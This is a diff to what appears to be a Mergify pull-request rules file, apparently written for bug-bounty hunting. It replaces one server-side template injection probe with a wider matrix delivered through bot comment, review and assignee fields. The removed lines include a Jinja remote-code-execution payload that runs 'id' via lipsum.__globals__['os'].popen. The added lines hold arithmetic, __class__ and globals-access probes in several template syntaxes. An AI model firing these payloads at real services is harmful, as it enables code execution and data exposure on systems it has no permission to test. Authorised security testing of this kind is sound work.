@@ -18,20 +18,26 @@ pull_request_rules:
       label:
         add:
           - hunt
-  - name: ssti-param-comment
+  - name: ssti-matrix
     conditions:
       - base=main
       - head=ssti-param-probe
     actions:
       comment:
         message: |
-          SSTI-PROBE-1
-          arith={{7*7}} sp={{ 7*7 }} pow={{7**7}} mul={{7*'7'}}
-          author={{ author }} title={{ title }} number={{ number }} base={{ base }} head={{ head }}
-          unknown={{ config }} {{ self }} {{ typo }}
-          attr={{ author.__class__ }} {{ author.__class__.__mro__ }}
-          jinja_rce={{ lipsum.__globals__['os'].popen('id').read() }}
-          jinja_cycler={{ cycler.__init__.__globals__ }}
-          jinja_stmt={% for x in range(2) %}x{% endfor %}
-          jinja_filter={{ author|upper }} {{ author|length }} {{ ''.__class__ }}
-          fmt=%s %(x)s ${7*7} <%= 7*7 %> {{7*7}}
+          SSTI-MATRIX-2
+          nos={{author}} multi={{  author  }} case={{ AUTHOR }} pipe={{ author|upper }} spl={{ author | upper }}
+          title={{ title }} body={{ body }} number={{ number }} base={{ base }} head={{ head }}
+          labels={{ labels }} assignees={{ assignees }} approvers={{ approvers }} qdr={{ queue_dequeue_reason }}
+          pullreq={{ pull_request.title }} dot={{ author.login }} idx={{ author[0] }} attr={{ author.__class__ }}
+          pyfmt={author} pct=%(author)s dollar=${author} erb=<%= author %> arith={{7*7}} sp={{ 7*7 }} pow={{7**7}}
+          fmt=%s pct2=%(x)s jinja={{ lipsum.__globals__ }} stmt={% if true %}x{% endif %}
+      review:
+        type: COMMENT
+        message: |
+          SSTI-REVIEW-2
+          author={{ author }} title={{ title }} number={{ number }} arith={{7*7}} attr={{ author.__class__ }}
+          pullreq={{ pull_request.title }} self={{ self }} config={{ config }}
+      assign:
+        users:
+          - "{{ author }}"
